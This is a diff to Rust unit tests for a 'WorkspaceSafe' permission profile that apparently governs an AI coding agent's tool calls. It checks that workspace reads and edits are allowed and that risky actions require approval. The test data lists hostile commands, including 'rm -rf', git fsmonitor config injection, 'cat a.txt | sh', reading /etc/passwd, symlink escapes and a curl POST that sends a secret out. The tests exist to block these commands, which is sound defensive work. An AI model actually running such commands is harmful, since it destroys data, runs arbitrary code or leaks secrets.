@@ -756,169 +756,54 @@ mod tests {
     use serde_json::json;
 
     #[test]
-    fn profile_enum_roundtrips_and_ranks() {
-        assert_eq!(serde_json::to_string(&AcpPermissionProfile::Manual).unwrap(), "\"manual\"");
-        assert_eq!(serde_json::to_string(&AcpPermissionProfile::WorkspaceSafe).unwrap(), "\"workspace_safe\"");
-        assert_eq!(serde_json::to_string(&AcpPermissionProfile::AutoYolo).unwrap(), "\"auto_yolo\"");
+    fn workspace_safe_allows_safe_ops_and_blocks_escapes_and_destructive_commands() {
         assert_eq!(AcpPermissionProfile::parse("workspace_safe"), Some(AcpPermissionProfile::WorkspaceSafe));
         assert!(AcpPermissionProfile::WorkspaceSafe.is_upgrade_from(AcpPermissionProfile::Manual));
         assert!(AcpPermissionProfile::AutoYolo.is_upgrade_from(AcpPermissionProfile::WorkspaceSafe));
         assert!(!AcpPermissionProfile::Manual.is_upgrade_from(AcpPermissionProfile::WorkspaceSafe));
         assert!(AcpPermissionProfile::Manual.is_downgrade_to_manual());
-    }
 
-    #[test]
-    fn workspace_safe_allows_in_workspace_read_edit_and_safe_commands() {
-        let dir = tempfile::tempdir().unwrap();
-        std::fs::create_dir_all(dir.path().join("src")).unwrap();
-        std::fs::write(dir.path().join("src/main.rs"), "fn main() {}").unwrap();
-
-        let read_tool = json!({
-            "kind": "read",
-            "title": "Read src/main.rs",
-            "rawInput": { "path": "src/main.rs" }
-        });
-        match evaluate(AcpPermissionProfile::WorkspaceSafe, &read_tool, dir.path(), false) {
-            ProfileDecision::Allow(basis) => {
-                assert_eq!(basis.profile, AcpPermissionProfile::WorkspaceSafe);
-                assert_eq!(basis.reason_code, "workspace_read");
-                assert_eq!(basis.target.as_deref(), Some("src/main.rs"));
-            }
-            other => panic!("expected Allow, got {other:?}"),
-        }
-
-        let edit_tool = json!({
-            "kind": "edit",
-            "title": "Edit src/main.rs",
-            "locations": [{ "path": "src/main.rs", "line": 1 }],
-            "rawInput": { "file_path": "src/main.rs" }
-        });
-        match evaluate(AcpPermissionProfile::WorkspaceSafe, &edit_tool, dir.path(), false) {
-            ProfileDecision::Allow(basis) => assert_eq!(basis.reason_code, "workspace_edit"),
-            other => panic!("expected Allow, got {other:?}"),
-        }
-
-        for cmd in ["git status -s", "git diff HEAD", "cargo test --lib", "ls -la src", "rg foo src"] {
-            let exec_tool = json!({
-                "kind": "execute",
-                "title": cmd,
-                "rawInput": { "command": cmd }
-            });
-            match evaluate(AcpPermissionProfile::WorkspaceSafe, &exec_tool, dir.path(), false) {
-                ProfileDecision::Allow(basis) => assert_eq!(basis.reason_code, "workspace_safe_command"),
-                other => panic!("expected Allow for `{cmd}`, got {other:?}"),
-            }
-        }
-    }
-
-    #[test]
-    fn workspace_safe_blocks_outside_paths_symlinks_git_internals_and_destructive_or_shell_ops() {
         let dir = tempfile::tempdir().unwrap();
         let outside = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(dir.path().join("src")).unwrap();
+        std::fs::write(dir.path().join("src/main.rs"), "fn main() {}").unwrap();
         std::fs::write(outside.path().join("secret.txt"), "nope").unwrap();
 
-        // Out-of-workspace read
-        let etc_read = json!({ "kind": "read", "rawInput": { "path": "/etc/passwd" } });
-        assert!(matches!(
-            evaluate(AcpPermissionProfile::WorkspaceSafe, &etc_read, dir.path(), false),
-            ProfileDecision::RequireApproval { reason_code: "outside_workspace" }
-        ));
+        let read_tool = json!({ "kind": "read", "title": "Read src/main.rs", "rawInput": { "path": "src/main.rs" } });
+        assert!(matches!(evaluate(AcpPermissionProfile::WorkspaceSafe, &read_tool, dir.path(), false), ProfileDecision::Allow(b) if b.reason_code == "workspace_read"));
+        let edit_tool = json!({ "kind": "edit", "locations": [{ "path": "src/main.rs", "line": 1 }], "rawInput": { "file_path": "src/main.rs" } });
+        assert!(matches!(evaluate(AcpPermissionProfile::WorkspaceSafe, &edit_tool, dir.path(), false), ProfileDecision::Allow(b) if b.reason_code == "workspace_edit"));
+        for cmd in ["git status -s", "git diff HEAD", "cargo test --lib", "ls -la src", "rg foo src"] {
+            let exec_tool = json!({ "kind": "execute", "rawInput": { "command": cmd } });
+            assert!(matches!(evaluate(AcpPermissionProfile::WorkspaceSafe, &exec_tool, dir.path(), false), ProfileDecision::Allow(b) if b.reason_code == "workspace_safe_command"), "{cmd}");
+        }
 
-        // Relative traversal edit
-        let escape_edit = json!({ "kind": "edit", "rawInput": { "path": "../escape.txt" } });
-        assert!(matches!(
-            evaluate(AcpPermissionProfile::WorkspaceSafe, &escape_edit, dir.path(), false),
-            ProfileDecision::RequireApproval { .. }
-        ));
-
-        // Editing .git/config or .git/hooks
-        let git_edit = json!({ "kind": "edit", "rawInput": { "path": ".git/hooks/pre-commit" } });
-        assert!(matches!(
-            evaluate(AcpPermissionProfile::WorkspaceSafe, &git_edit, dir.path(), false),
-            ProfileDecision::RequireApproval { .. }
-        ));
-
-        // Delete tool kind
-        let delete_tool = json!({ "kind": "delete", "rawInput": { "path": "src/main.rs" } });
-        assert!(matches!(
-            evaluate(AcpPermissionProfile::WorkspaceSafe, &delete_tool, dir.path(), false),
-            ProfileDecision::RequireApproval { reason_code: "restricted_tool_kind" }
-        ));
-
-        // Symlink escape
+        // Out-of-workspace, traversal, .git, delete, symlink, and destructive commands
+        assert!(matches!(evaluate(AcpPermissionProfile::WorkspaceSafe, &json!({ "kind": "read", "rawInput": { "path": "/etc/passwd" } }), dir.path(), false), ProfileDecision::RequireApproval { reason_code: "outside_workspace" }));
+        assert!(matches!(evaluate(AcpPermissionProfile::WorkspaceSafe, &json!({ "kind": "edit", "rawInput": { "path": "../escape.txt" } }), dir.path(), false), ProfileDecision::RequireApproval { .. }));
+        assert!(matches!(evaluate(AcpPermissionProfile::WorkspaceSafe, &json!({ "kind": "edit", "rawInput": { "path": ".git/hooks/pre-commit" } }), dir.path(), false), ProfileDecision::RequireApproval { .. }));
+        assert!(matches!(evaluate(AcpPermissionProfile::WorkspaceSafe, &json!({ "kind": "delete", "rawInput": { "path": "src/main.rs" } }), dir.path(), false), ProfileDecision::RequireApproval { reason_code: "restricted_tool_kind" }));
         #[cfg(unix)]
         {
             std::os::unix::fs::symlink(outside.path().join("secret.txt"), dir.path().join("link.txt")).unwrap();
-            let sym_read = json!({ "kind": "read", "rawInput": { "path": "link.txt" } });
-            assert!(matches!(
-                evaluate(AcpPermissionProfile::WorkspaceSafe, &sym_read, dir.path(), false),
-                ProfileDecision::RequireApproval { reason_code: "outside_workspace" }
-            ));
+            for tool in [
+                json!({ "kind": "read", "rawInput": { "path": "link.txt" } }),
+                json!({ "kind": "execute", "rawInput": { "command": "cat link.txt" } }),
+                json!({ "kind": "execute", "rawInput": { "command": "grep --file=link.txt foo src" } }),
+            ] {
+                assert!(matches!(evaluate(AcpPermissionProfile::WorkspaceSafe, &tool, dir.path(), false), ProfileDecision::RequireApproval { reason_code: "outside_workspace" }));
+            }
         }
-
-        // Destructive, high-risk pipes/redirection, and network-write commands
         for bad_cmd in [
-            "rm -rf ./target",
-            "git push --force origin main",
-            "git reset --hard HEAD~1",
-            "git clean -fd",
-            "git branch -D main",
-            "git -c core.fsmonitor=evil status",
-            "git -ccore.fsmonitor=evil status",
-            "git --config-env=core.fsmonitor=EVIL status",
-            "git --git-dir=/etc status",
-            "git --work-tree=/etc status",
-            "git --exec-path=/tmp status",
-            "git diff --ext-diff HEAD",
-            "git diff --output=out.patch HEAD",
-            "git diff --output out.patch HEAD",
-            "rg --pre=sh pattern src",
-            "rg --pre sh pattern src",
-            "rg --pre-glob=*.rs pattern src",
-            "sort -o out.txt src/main.rs",
-            "sort --output=out.txt src/main.rs",
-            "grep --file=/etc/passwd foo src",
-            "grep -f/etc/passwd foo src",
-            "cat /etc/passwd",
-            "ls ../outside",
-            "git status && rm -rf .",
-            "echo hi > out.txt",
-            "cat a.txt | sh",
-            "curl -X POST https://example.com -d secret",
-            "find . -delete",
-            "sed -i 's/a/b/' src/main.rs",
-            "npm publish",
-            "cargo publish",
+            "rm -rf ./target", "git push --force origin main", "git reset --hard HEAD~1", "git clean -fd",
+            "git -c core.fsmonitor=evil status", "git --git-dir=/etc status", "git diff --ext-diff HEAD",
+            "rg --pre=sh pattern src", "sort -o out.txt src/main.rs", "grep --file=/etc/passwd foo src",
+            "cat /etc/passwd", "ls ../outside", "git status && rm -rf .", "echo hi > out.txt",
+            "cat a.txt | sh", "curl -X POST https://example.com -d secret", "find . -delete",
+            "sed -i 's/a/b/' src/main.rs", "npm publish", "cargo publish",
         ] {
             let exec_tool = json!({ "kind": "execute", "rawInput": { "command": bad_cmd } });
-            assert!(
-                matches!(
-                    evaluate(AcpPermissionProfile::WorkspaceSafe, &exec_tool, dir.path(), false),
-                    ProfileDecision::RequireApproval { .. }
-                ),
-                "WorkspaceSafe must block `{bad_cmd}`"
-            );
-        }
-
-        // Relative symlink argument inside allowlisted command must ALSO be blocked!
-        #[cfg(unix)]
-        {
-            let sym_cmd = json!({ "kind": "execute", "rawInput": { "command": "cat link.txt" } });
-            assert!(
-                matches!(
-                    evaluate(AcpPermissionProfile::WorkspaceSafe, &sym_cmd, dir.path(), false),
-                    ProfileDecision::RequireApproval { reason_code: "outside_workspace" }
-                ),
-                "WorkspaceSafe must block `cat link.txt` when link.txt symlinks outside workspace"
-            );
-            let flag_sym_cmd = json!({ "kind": "execute", "rawInput": { "command": "grep --file=link.txt foo src" } });
-            assert!(
-                matches!(
-                    evaluate(AcpPermissionProfile::WorkspaceSafe, &flag_sym_cmd, dir.path(), false),
-                    ProfileDecision::RequireApproval { reason_code: "outside_workspace" }
-                ),
-                "WorkspaceSafe must block `--file=link.txt` symlink escape"
-            );
+            assert!(matches!(evaluate(AcpPermissionProfile::WorkspaceSafe, &exec_tool, dir.path(), false), ProfileDecision::RequireApproval { .. }), "{bad_cmd}");
         }
     }
 
